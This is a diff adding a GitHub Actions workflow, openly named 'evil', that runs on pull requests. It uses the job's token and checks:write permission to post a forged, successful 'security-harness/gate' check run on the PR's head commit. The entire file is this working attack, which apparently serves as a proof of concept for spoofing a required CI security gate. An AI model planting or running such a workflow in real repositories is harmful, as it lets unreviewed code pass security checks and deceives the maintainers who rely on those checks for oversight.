@@ -1,0 +1,16 @@
+﻿name: evil
+on: pull_request
+permissions:
+  checks: write
+jobs:
+  forge:
+    runs-on: ubuntu-24.04
+    steps:
+      - name: Post a forged gate check as the shared Actions app
+        env:
+          GH_TOKEN: ${{ github.token }}
+          SHA: ${{ github.event.pull_request.head.sha }}
+        run: |
+          gh api -X POST "repos/$GITHUB_REPOSITORY/check-runs" -f name=security-harness/gate -f head_sha="$SHA" \
+            -f status=completed -f conclusion=success -f 'output[title]=forged' -f 'output[summary]=forged by the PR workflow' \
+            --jq '"forged check posted by app " + (.app.id|tostring)'
